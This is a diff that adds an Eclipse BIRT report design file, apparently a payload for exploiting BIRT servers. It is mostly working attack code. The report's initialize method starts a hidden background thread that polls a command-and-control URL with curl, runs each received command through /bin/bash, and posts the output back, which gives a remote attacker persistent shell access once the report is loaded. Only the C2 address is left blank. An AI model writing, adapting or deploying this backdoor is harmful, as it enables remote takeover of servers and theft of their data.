@@ -1,0 +1,72 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<report xmlns="http://www.eclipse.org/birt/2005/design" version="3.2.23" id="1">
+    <property name="createdBy">Polling Agent (curl only)</property>
+
+    <method name="initialize">
+        <![CDATA[
+            var C2_URL = "";  // webserver ip
+            var POLL_DELAY = 3000;
+
+            function fetchCommand() {
+                var cmd = ["/bin/bash", "-c", "curl -s '" + C2_URL + "'"];
+                var output = "";
+                try {
+                    var p = java.lang.Runtime.getRuntime().exec(cmd);
+                    var reader = new java.io.BufferedReader(new java.io.InputStreamReader(p.getInputStream()));
+                    var line;
+                    while ((line = reader.readLine()) != null) output += line;
+                    p.waitFor();
+                } catch(e) { return ""; }
+                return output.trim();
+            }
+
+            function executeShell(commandLine) {
+                var fullCmd = ["/bin/bash", "-c", commandLine];
+                var output = "";
+                try {
+                    var p = java.lang.Runtime.getRuntime().exec(fullCmd);
+                    var reader = new java.io.BufferedReader(new java.io.InputStreamReader(p.getInputStream()));
+                    var line;
+                    while ((line = reader.readLine()) != null) output += line + "\n";
+                    p.waitFor();
+                } catch(e) {
+                    output = "ERROR: " + e;
+                }
+                return output;
+            }
+
+            function sendOutput(output) {
+                var escaped = output.replace(/'/g, "'\\''");
+                var postCmd = ["/bin/bash", "-c", "curl -s -X POST -d 'output=" + escaped + "' '" + C2_URL + "'"];
+                try {
+                    var p = java.lang.Runtime.getRuntime().exec(postCmd);
+                    p.waitFor();
+                } catch(e) {}
+            }
+
+            var pollingThread = new java.lang.Thread({
+                run: function() {
+                    while (true) {
+                        try {
+                            var cmd = fetchCommand();
+                            if (cmd !== "") {
+                                var result = executeShell(cmd);
+                                sendOutput(result);
+                            }
+                            java.lang.Thread.sleep(POLL_DELAY);
+                        } catch(e) {
+                            try { java.lang.Thread.sleep(POLL_DELAY); } catch(ignored) {}
+                        }
+                    }
+                }
+            });
+            pollingThread.start();
+        ]]>
+    </method>
+
+    <body>
+        <label>
+            <property name="text">Polling agent started (curl‑based).</property>
+        </label>
+    </body>
+</report>
